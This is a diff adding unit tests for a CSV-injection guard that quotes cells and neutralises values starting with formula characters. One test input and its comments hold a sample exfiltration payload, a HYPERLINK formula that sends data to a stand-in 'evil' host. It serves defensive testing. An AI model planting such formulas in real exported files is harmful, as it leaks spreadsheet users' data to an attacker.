@@ -1,4 +1,5 @@
 import { describe, it, expect, vi, beforeEach } from 'vitest';
+import { escapeCsvCell } from '../LogsPage';
 import { render, screen, fireEvent, within } from '@testing-library/react';
 import { MemoryRouter } from 'react-router';
 import type * as ReactRouter from 'react-router';
@@ -102,6 +103,37 @@ beforeEach(() => {
     isError: false,
     error: null,
   } as RunsQueryResult);
+});
+
+describe('escapeCsvCell (web-28-F1 CSV injection guard)', () => {
+  it('wraps a plain value in double-quotes', () => {
+    expect(escapeCsvCell('hello')).toBe('"hello"');
+  });
+
+  it('doubles embedded double-quotes (RFC 4180)', () => {
+    expect(escapeCsvCell('say "hi"')).toBe('"say ""hi"""');
+  });
+
+  it('prefixes a formula-starting cell with a tab to neutralize injection', () => {
+    // Tab prefix is added, then embedded double-quotes are doubled per RFC 4180.
+    // Input: =HYPERLINK("http://evil/?data")
+    // Safe:  \t=HYPERLINK("http://evil/?data")
+    // Quoted: "\t=HYPERLINK(""http://evil/?data"")"
+    expect(escapeCsvCell('=HYPERLINK("http://evil/?data")')).toBe('"\t=HYPERLINK(""http://evil/?data"")"');
+  });
+
+  it.each([
+    ['=formula', '"\t=formula"'],
+    ['+1', '"\t+1"'],
+    ['-1', '"\t-1"'],
+    ['@SUM', '"\t@SUM"'],
+  ])('neutralizes leading %s', (input, expected) => {
+    expect(escapeCsvCell(input)).toBe(expected);
+  });
+
+  it('does not prefix a normal flow name starting with a letter', () => {
+    expect(escapeCsvCell('My Flow')).toBe('"My Flow"');
+  });
 });
 
 describe('LogsPage', () => {
